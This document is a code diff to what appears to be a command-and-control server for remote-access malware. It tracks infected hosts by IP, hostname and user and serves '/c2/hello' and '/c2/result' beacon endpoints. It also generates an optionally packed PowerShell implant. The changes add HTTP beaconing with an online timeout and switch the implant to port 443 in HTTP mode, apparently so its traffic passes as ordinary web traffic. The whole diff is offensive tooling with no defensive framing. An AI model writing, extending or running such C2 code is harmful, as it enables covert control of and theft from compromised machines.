@@ -32,6 +32,7 @@ class Session:
         self.id = sid
         self.peer = peer
         self.info = {}
+        self.transport = "tcp"
         self.connected = True
         self.connected_at = time.time()
         self.last_seen = time.time()
@@ -41,9 +42,13 @@ class Session:
         self.lock = threading.RLock()
 
     def summary(self):
+        if self.transport == "http":
+            online = self.connected and (time.time() - self.last_seen) < 45
+        else:
+            online = self.connected
         return {
             "id": self.id,
-            "status": "online" if self.connected else "offline",
+            "status": "online" if online else "offline",
             "ip": self.peer,
             "hostname": self.info.get("hostname", "unknown"),
             "user": self.info.get("user", "unknown"),
@@ -98,13 +103,14 @@ class State:
 state = State()
 
 
-def register_session(sid, info, peer):
+def register_session(sid, info, peer, transport="tcp"):
     with state.lock:
         sess = state.sessions.get(sid)
         if sess is None:
             sess = Session(sid, peer)
             state.sessions[sid] = sess
         sess.peer = peer
+        sess.transport = transport
         sess.info = info or {}
         sess.connected = True
         sess.connected_at = time.time()
@@ -250,8 +256,11 @@ class PanelHandler(BaseHTTPRequestHandler):
         self.send_header("Cache-Control", "no-store")
         for k, v in (extra or {}).items():
             self.send_header(k, v)
-        self.end_headers()
-        self.wfile.write(body)
+        try:
+            self.end_headers()
+            self.wfile.write(body)
+        except (BrokenPipeError, ConnectionResetError, OSError):
+            pass
 
     def _err(self, code, msg):
         self._send(code, {"error": msg})
@@ -382,6 +391,7 @@ class PanelHandler(BaseHTTPRequestHandler):
             if q.get("transport", ["tcp"])[0].lower() == "http":
                 src = src.replace('[ValidateSet("Tcp","Http")][string]$Transport = "Tcp"',
                                   '[ValidateSet("Tcp","Http")][string]$Transport = "Http"')
+                src = src.replace("$Port = " + str(port), "$Port = 443")
             if q.get("pack", ["0"])[0] in ("1", "true", "yes"):
                 src = pack_ps1(src)
             return self._send(200, src, "application/octet-stream",
@@ -416,7 +426,7 @@ class PanelHandler(BaseHTTPRequestHandler):
         if path == "/c2/hello":
             body = self._body()
             sid = str(body.get("id") or ("wta-" + uuid.uuid4().hex[:12]))
-            register_session(sid, body.get("info") or {}, self.client_address[0])
+            register_session(sid, body.get("info") or {}, self.client_address[0], "http")
             return self._send(200, {"ok": True, "id": sid})
 
         if path == "/c2/result":
